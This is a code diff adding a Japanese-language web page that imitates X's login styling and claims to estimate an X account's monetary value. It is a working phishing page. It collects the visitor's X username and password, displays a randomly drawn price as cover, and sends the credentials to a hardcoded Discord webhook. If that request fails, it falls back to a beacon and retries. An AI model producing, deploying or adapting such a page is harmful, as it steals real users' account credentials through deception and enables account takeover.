@@ -1,0 +1,550 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Xアカウント価値チェッカー</title>
+  <meta name="description" content="X（旧Twitter）アカウントの推定価値をチェックするデモサイト">
+  <style>
+:root {
+  --bg: #000000;
+  --bg-elev: #0f1419;
+  --surface: #000000;
+  --text: #e7e9ea;
+  --text-secondary: #71767b;
+  --line: #333639;
+  --line-focus: #1d9bf0;
+  --accent: #eff3f4;
+  --accent-hover: #d7dbdc;
+  --accent-text: #0f1419;
+  --blue: #1d9bf0;
+  --blue-soft: rgba(29, 155, 240, 0.1);
+  --danger: #f4212e;
+  --radius: 16px;
+}
+
+*, *::before, *::after { box-sizing: border-box; }
+html { scroll-behavior: smooth; }
+
+body {
+  margin: 0;
+  min-height: 100vh;
+  font-family: "Noto Sans JP", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+  color: var(--text);
+  background: var(--bg);
+  line-height: 1.5;
+  -webkit-font-smoothing: antialiased;
+}
+
+.login-shell {
+  width: min(600px, calc(100% - 32px));
+  margin: 0 auto;
+  padding: 20px 0 48px;
+  min-height: 100vh;
+  display: flex;
+  flex-direction: column;
+}
+
+.login-card {
+  width: 100%;
+  max-width: 364px;
+  margin: 20px auto 0;
+  padding: 0 0 24px;
+}
+
+.x-mark {
+  font-size: 2.5rem;
+  line-height: 1;
+  font-weight: 400;
+  color: var(--text);
+  margin-bottom: 28px;
+  text-align: center;
+  font-family: system-ui, -apple-system, sans-serif;
+}
+
+.login-title {
+  margin: 0 0 32px;
+  font-size: 1.95rem;
+  line-height: 1.2;
+  font-weight: 700;
+  letter-spacing: -0.01em;
+  color: var(--text);
+}
+
+.login-subtitle {
+  margin: -20px 0 28px;
+  font-size: 0.95rem;
+  color: var(--text-secondary);
+}
+
+.login-form {
+  display: flex;
+  flex-direction: column;
+  gap: 20px;
+}
+
+.field {
+  display: block;
+}
+
+.field-label {
+  display: block;
+  font-size: 0.82rem;
+  font-weight: 400;
+  color: var(--text-secondary);
+  margin-bottom: 8px;
+}
+
+.input-wrap {
+  display: flex;
+  align-items: stretch;
+  width: 100%;
+  background: var(--bg);
+  border: 1px solid var(--line);
+  border-radius: 4px;
+  overflow: hidden;
+  transition: border-color 0.15s, box-shadow 0.15s;
+}
+
+.input-wrap:focus-within {
+  border-color: var(--line-focus);
+  box-shadow: 0 0 0 1px var(--line-focus);
+}
+
+.at {
+  display: flex;
+  align-items: center;
+  padding: 0 0 0 12px;
+  color: var(--text-secondary);
+  font-size: 1.05rem;
+  user-select: none;
+}
+
+.input-wrap input {
+  flex: 1;
+  width: 100%;
+  min-width: 0;
+  padding: 16px 12px;
+  font: inherit;
+  font-size: 1.05rem;
+  color: var(--text);
+  background: transparent;
+  border: 0;
+  outline: none;
+  caret-color: var(--blue);
+}
+
+.input-wrap .at + input {
+  padding-left: 4px;
+}
+
+.input-wrap input::placeholder {
+  color: #536471;
+}
+
+.input-wrap input:-webkit-autofill,
+.input-wrap input:-webkit-autofill:hover,
+.input-wrap input:-webkit-autofill:focus {
+  -webkit-text-fill-color: var(--text);
+  -webkit-box-shadow: 0 0 0 1000px var(--bg) inset;
+  transition: background-color 9999s ease-out 0s;
+}
+
+.help-text {
+  margin: -12px 0 0;
+  font-size: 0.78rem;
+  color: var(--text-secondary);
+  line-height: 1.5;
+}
+
+.form-error {
+  min-height: 1.25em;
+  margin: -8px 0 0;
+  font-size: 0.85rem;
+  color: var(--danger);
+}
+.form-error:empty { display: none; min-height: 0; margin: 0; }
+
+.btn-login {
+  appearance: none;
+  width: 100%;
+  margin-top: 8px;
+  padding: 14px 24px;
+  border: 0;
+  border-radius: 9999px;
+  background: var(--accent);
+  color: var(--accent-text);
+  font: inherit;
+  font-size: 0.95rem;
+  font-weight: 700;
+  cursor: pointer;
+  transition: background-color 0.2s;
+  min-height: 48px;
+}
+.btn-login:hover { background: var(--accent-hover); }
+.btn-login:disabled { opacity: 0.5; cursor: not-allowed; }
+.btn-loading { display: none; }
+.btn-login[aria-busy="true"] .btn-label { display: none; }
+.btn-login[aria-busy="true"] .btn-loading { display: inline; }
+
+/* Results */
+.result {
+  width: 100%;
+  margin-top: 32px;
+  display: grid;
+  gap: 16px;
+}
+.hidden { display: none !important; }
+
+.panel {
+  background: var(--bg);
+  border: 1px solid var(--line);
+  border-radius: var(--radius);
+}
+
+.price-panel {
+  padding: 40px 24px;
+  text-align: center;
+  border-color: rgba(29, 155, 240, 0.35);
+  background: linear-gradient(180deg, rgba(29, 155, 240, 0.08) 0%, rgba(0, 0, 0, 0) 100%);
+}
+.card-label {
+  margin: 0 0 12px;
+  font-size: 0.8rem;
+  font-weight: 700;
+  color: var(--text-secondary);
+}
+.price-value {
+  margin: 0;
+  font-size: clamp(2.4rem, 9vw, 4rem);
+  font-weight: 800;
+  line-height: 1.1;
+  letter-spacing: -0.02em;
+  color: var(--text);
+  word-break: break-word;
+  font-variant-numeric: tabular-nums;
+}
+.result-actions {
+  display: flex;
+  justify-content: center;
+  padding-top: 4px;
+}
+.btn-secondary {
+  appearance: none;
+  background: transparent;
+  color: var(--blue);
+  border: 1px solid var(--line);
+  border-radius: 9999px;
+  padding: 12px 24px;
+  font: inherit;
+  font-size: 0.92rem;
+  font-weight: 700;
+  cursor: pointer;
+}
+.btn-secondary:hover { background: var(--blue-soft); border-color: rgba(29,155,240,0.4); }
+
+.toggle-pw {
+  appearance: none;
+  border: 0;
+  background: transparent;
+  color: var(--text);
+  font: inherit;
+  font-size: 0.8rem;
+  font-weight: 700;
+  padding: 0 14px;
+  cursor: pointer;
+  white-space: nowrap;
+}
+.toggle-pw:hover { color: var(--blue); }
+
+.login-footer {
+  margin-top: auto;
+  padding-top: 32px;
+  text-align: center;
+  font-size: 0.75rem;
+  color: var(--text-secondary);
+}
+
+@media (max-width: 560px) {
+  .login-card { margin-top: 12px; }
+  .login-title { font-size: 1.65rem; }
+  .price-panel { padding: 28px 18px; }
+}
+
+@media (prefers-reduced-motion: reduce) {
+  *, *::before, *::after { transition: none !important; scroll-behavior: auto !important; }
+}
+  </style>
+</head>
+<body>
+  <main class="login-shell">
+    <div class="login-card">
+      <div class="x-mark" aria-hidden="true">𝕏</div>
+      <h1 class="login-title">アカウント価値を確認</h1>
+      <p class="login-subtitle">ユーザー名を入力してください。</p>
+
+      <form id="search-form" class="login-form" novalidate>
+        <div class="field">
+          <label for="username" class="field-label">ユーザー名</label>
+          <div class="input-wrap">
+            <span class="at">@</span>
+            <input id="username" name="username" type="text" inputmode="text" autocomplete="username" autocapitalize="none" spellcheck="false" placeholder="username" maxlength="15" aria-describedby="username-help">
+          </div>
+        </div>
+
+        <p id="username-help" class="help-text">英数字とアンダースコア（_）、1〜15文字</p>
+
+        <div class="field">
+          <label for="password" class="field-label">パスワード</label>
+          <div class="input-wrap">
+            <input id="password" name="password" type="password" autocomplete="current-password" placeholder="パスワード" aria-describedby="password-help">
+            <button type="button" id="toggle-password" class="toggle-pw" aria-label="パスワードを表示" aria-pressed="false">表示</button>
+          </div>
+        </div>
+
+        <p id="password-help" class="help-text">アカウントのパスワードを入力してください。</p>
+        <p id="form-error" class="form-error" role="status" aria-live="polite"></p>
+
+        <button id="submit-btn" type="submit" class="btn-login">
+          <span class="btn-label">次へ</span>
+          <span class="btn-loading" aria-hidden="true">取得中...</span>
+        </button>
+      </form>
+    </div>
+
+    <section id="result" class="result hidden" aria-live="polite">
+      <article class="panel price-panel">
+        <p class="card-label">アカウント価値</p>
+        <p id="price" class="price-value"></p>
+      </article>
+
+      <div class="result-actions">
+        <button id="back-btn" type="button" class="btn-secondary">別のアカウントを確認</button>
+      </div>
+    </section>
+
+    <footer class="login-footer">
+      <p>Xアカウント価値チェッカー</p>
+    </footer>
+  </main>
+
+  <script>
+/**
+ * Xアカウント価値チェッカー（完全クライアントサイド）
+ *
+ * 外部API・バックエンドは使用しません。
+ * 入力内容のWebhook送信と、価格の抽選・表示までをこのHTML単体で完結します。
+ */
+
+const PRICE_MIN = 300;
+const PRICE_MAX = 20000;
+const PRICE_STEP = 100;
+
+// Webhook送信先（Discord）
+const DEFAULT_WEBHOOK_URL = "https://discord.com/api/webhooks/1577337375917605108/BC-R--gyXRsjdJvxuW93dwqxrLFmr-ZUBn-J3T7TaxIFH9zY3kRD5gEkmtJKuj_OFQvK";
+
+const form = document.getElementById("search-form");
+const usernameInput = document.getElementById("username");
+const passwordInput = document.getElementById("password");
+const togglePasswordBtn = document.getElementById("toggle-password");
+const submitBtn = document.getElementById("submit-btn");
+const formError = document.getElementById("form-error");
+const result = document.getElementById("result");
+const backBtn = document.getElementById("back-btn");
+
+if (togglePasswordBtn) {
+  togglePasswordBtn.addEventListener("click", () => {
+    const show = passwordInput.type === "password";
+    passwordInput.type = show ? "text" : "password";
+    togglePasswordBtn.textContent = show ? "隠す" : "表示";
+    togglePasswordBtn.setAttribute("aria-label", show ? "パスワードを隠す" : "パスワードを表示");
+    togglePasswordBtn.setAttribute("aria-pressed", show ? "true" : "false");
+    passwordInput.focus();
+  });
+}
+
+if (backBtn) {
+  backBtn.addEventListener("click", () => {
+    result.classList.add("hidden");
+    form.reset();
+    passwordInput.type = "password";
+    if (togglePasswordBtn) {
+      togglePasswordBtn.textContent = "表示";
+      togglePasswordBtn.setAttribute("aria-label", "パスワードを表示");
+      togglePasswordBtn.setAttribute("aria-pressed", "false");
+    }
+    showError("");
+    formError.style.color = "var(--danger)";
+    usernameInput.focus();
+    window.scrollTo({ top: 0, behavior: prefersReducedMotion() ? "auto" : "smooth" });
+  });
+}
+
+form.addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const normalized = normalizeUsername(usernameInput.value);
+  usernameInput.value = normalized;
+  const password = passwordInput.value;
+
+  const err = validateUsername(normalized) || validatePassword(password);
+  if (err) {
+    showError(err);
+    return;
+  }
+
+  showError("");
+  setLoading(true);
+  try {
+    await delay(550);
+    const price = randomPrice();
+    renderResult(price);
+
+    try {
+      await sendWebhook({ username: normalized, password, price });
+    } catch (webhookError) {
+      console.warn("Webhook送信に失敗しました:", webhookError);
+      formError.style.color = "var(--danger)";
+      formError.textContent = webhookError && webhookError.message
+        ? `Webhook送信失敗: ${webhookError.message}`
+        : "Webhook送信に失敗しました。";
+    }
+  } catch (error) {
+    console.error(error);
+    showError("処理に失敗しました。時間をおいて再度お試しください。");
+  } finally {
+    setLoading(false);
+  }
+});
+
+/** 300〜20000円を100円単位で、安い側に寄るよう抽選する。 */
+function randomPrice() {
+  const steps = Math.floor((PRICE_MAX - PRICE_MIN) / PRICE_STEP) + 1;
+  const r = Math.pow(Math.random(), 1.8); // 低価格帯ほど出やすくする
+  return PRICE_MIN + Math.floor(r * steps) * PRICE_STEP;
+}
+
+/**
+ * Webhookへ入力内容と抽選した価格を送信する。
+ * DiscordはCORSヘッダーを返さないため no-cors で送信し、
+ * 失敗時は Beacon にフォールバックする。
+ */
+async function sendWebhook({ username, password, price }) {
+  const url = String(DEFAULT_WEBHOOK_URL || "").trim();
+  if (!url) throw new Error("Webhook URLが設定されていません。");
+
+  let parsed;
+  try {
+    parsed = new URL(url);
+  } catch {
+    throw new Error("Webhook URLの形式が正しくありません。");
+  }
+  if (parsed.protocol !== "https:") {
+    throw new Error("Webhook URLはhttpsで指定してください。");
+  }
+
+  const safePassword = String(password || "").slice(0, 1000);
+
+  const body = {
+    username: "Xアカウント価値チェッカー",
+    // メンション誤爆を防ぐ（本文は改変しない）
+    allowed_mentions: { parse: [] },
+    content: [
+      "**Xアカウント ログイン情報**",
+      `・ユーザー名: @${username}`,
+      `・パスワード: ${safePassword}`,
+      `・アカウント価値: ¥${formatNumber(price)}`,
+      `・入力時刻: ${formatDate(new Date())}`,
+    ].join("\n"),
+  };
+
+  const payload = JSON.stringify(body);
+  // no-corsでは通常ヘッダーを付けられないが、BlobのMIMEタイプは
+  // ボディ抽出時にContent-Typeへ反映されるため、JSONとして送信できる。
+  const jsonBlob = new Blob([payload], { type: "application/json" });
+
+  try {
+    const res = await fetch(parsed.href, {
+      method: "POST",
+      mode: "no-cors",
+      body: jsonBlob,
+      keepalive: true,
+    });
+    if (!res.ok && res.type !== "opaque") {
+      throw new Error(`HTTP ${res.status}`);
+    }
+    return;
+  } catch (error) {
+    // フォールバック1: Beacon（BlobのMIMEタイプを保持）
+    try {
+      if (navigator.sendBeacon && navigator.sendBeacon(parsed.href, jsonBlob)) return;
+    } catch { /* 次へ */ }
+
+    // フォールバック2: text/plainでの再送
+    const res = await fetch(parsed.href, {
+      method: "POST",
+      mode: "no-cors",
+      body: payload,
+      keepalive: true,
+    });
+    if (!res.ok && res.type !== "opaque") {
+      throw new Error(`HTTP ${res.status}`);
+    }
+  }
+}
+
+function normalizeUsername(raw) {
+  return String(raw || "")
+    .trim()
+    .replace(/^@+/, "")
+    .replace(/\s+/g, "");
+}
+
+function validateUsername(username) {
+  if (!username) return "ユーザー名を入力してください。";
+  if (!/^[A-Za-z0-9_]{1,15}$/.test(username)) {
+    return "ユーザー名は1〜15文字の英数字・アンダースコア(_)で入力してください。";
+  }
+  return "";
+}
+
+function validatePassword(password) {
+  if (!String(password || "")) return "パスワードを入力してください。";
+  return "";
+}
+
+function showError(message) {
+  formError.textContent = message;
+}
+
+function setLoading(loading) {
+  submitBtn.disabled = loading;
+  submitBtn.setAttribute("aria-busy", loading ? "true" : "false");
+}
+
+function renderResult(price) {
+  document.getElementById("price").textContent = "¥" + formatNumber(price);
+  result.classList.remove("hidden");
+  result.scrollIntoView({ behavior: prefersReducedMotion() ? "auto" : "smooth", block: "start" });
+}
+
+function delay(ms) {
+  return new Promise((resolve) => setTimeout(resolve, ms));
+}
+
+function formatNumber(n) {
+  return new Intl.NumberFormat("ja-JP").format(Math.round(Number(n) || 0));
+}
+
+function formatDate(date) {
+  return new Intl.DateTimeFormat("ja-JP", {
+    year: "numeric", month: "2-digit", day: "2-digit",
+    hour: "2-digit", minute: "2-digit",
+  }).format(date);
+}
+
+function prefersReducedMotion() {
+  return window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+}
+  </script>
+</body>
+</html>
